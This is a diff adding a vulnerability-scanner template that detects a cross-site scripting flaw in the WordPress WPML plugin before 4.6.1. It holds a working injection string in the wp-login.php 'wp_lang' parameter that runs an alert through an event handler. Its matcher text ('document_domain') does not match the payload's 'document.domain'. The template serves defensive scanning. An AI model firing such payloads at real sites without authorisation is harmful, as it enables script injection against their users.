@@ -1,0 +1,26 @@
+id: wpml-multilingual-cms-xss
+info:
+  name: WordPress WPML Multilingual CMS < 4.6.1 - Cross-Site Scripting
+  severity: high
+  tags:
+  - wordpress
+  - wp
+  - wp-plugin
+  - wpml
+  - xss
+  - sitepress-multilingual-cms
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/wp-login.php?wp_lang=%20=id=x+type=image%20id=xss%20onfoc<!>usin+alert(`document.domain`)%0c'
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - contains_all(body, "id=xss onfocusin= alert(`document_domain`)", "Lost your password?</a>")
+    - contains(content_type, "text/html")
+    - status_code == 200
+    condition: and
+fingerprint:
+  technologies:
+  - wordpress
